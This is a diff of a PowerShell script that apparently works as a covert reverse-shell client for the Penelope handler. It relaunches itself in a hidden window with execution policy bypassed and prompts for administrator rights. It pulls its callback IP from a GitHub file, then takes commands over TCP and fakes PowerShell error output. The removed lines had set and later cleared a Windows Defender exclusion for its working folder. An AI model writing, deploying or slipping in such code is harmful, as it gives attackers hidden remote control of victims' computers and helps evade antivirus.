@@ -7,10 +7,9 @@ $IpApi="https://api.github.com/repos/theodiesch-debug/lab-ip/contents/ip.txt?ref
 $isAdmin=([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
 if(-not $bg){$me=$PSCommandPath;if(-not $me){$me=$MyInvocation.MyCommand.Path};if($me){$a="-NoProfile -ExecutionPolicy Bypass -File `"$me`" -bg";$p=@{WindowStyle='Hidden';FilePath='powershell';ArgumentList=$a};if(-not $isAdmin){$p.Verb='RunAs'};Start-Process @p;exit}}
 if(-not $isAdmin){exit 1}
-function Cleanup{Remove-MpPreference -ExclusionPath $LabDir -EA $E;Remove-Item -LiteralPath $LabDir -Recurse -Force -EA $E}
+function Cleanup{Remove-Item -LiteralPath $LabDir -Recurse -Force -EA $E}
 $LabDir=Join-Path $env:TEMP ("k-"+[guid]::NewGuid().ToString("N"))
 New-Item -ItemType Directory -Path $LabDir -Force|Out-Null
-Add-MpPreference -ExclusionPath $LabDir
 function Get-LabTargets($u,$u2,$a){
  # API zuerst (zuverlaessig), dann raw/github als Extra - alle kombinieren.
  $raws=@()
@@ -55,7 +54,7 @@ while($true){
   $s=$c.GetStream();$e=[Text.Encoding]::ASCII;$lf=[char]10;$cr=[char]13;$buf="";$alive=$true
   try{
    # Kein Read-Timeout: Penelope sendet erst etwas, wenn ein Befehl kommt.
-   $s.ReadTimeout=0
+   $s.ReadTimeout=[System.Threading.Timeout]::Infinite
    while($alive){[byte[]]$b=New-Object byte[] 65535;$n=0;try{$n=$s.Read($b,0,$b.Length)}catch{break};if($n -le 0){break};$buf+=$e.GetString($b,0,$n)
     while(($i=$buf.IndexOf($lf)) -ge 0){$line=$buf.Substring(0,$i+1);$buf=$buf.Substring($i+1);$cmd=$line.TrimEnd($cr,$lf);$out=""
      if($cmd -match '^\s*([A-Za-z]{4})=([A-Za-z]{4})\s+[A-Za-z]{4}=[A-Za-z]{4};\s*echo'){$out="The term '$($Matches[1])=$($Matches[2])' is not recognized as the name of a cmdlet, function, script file, or operable program.`r`n"}
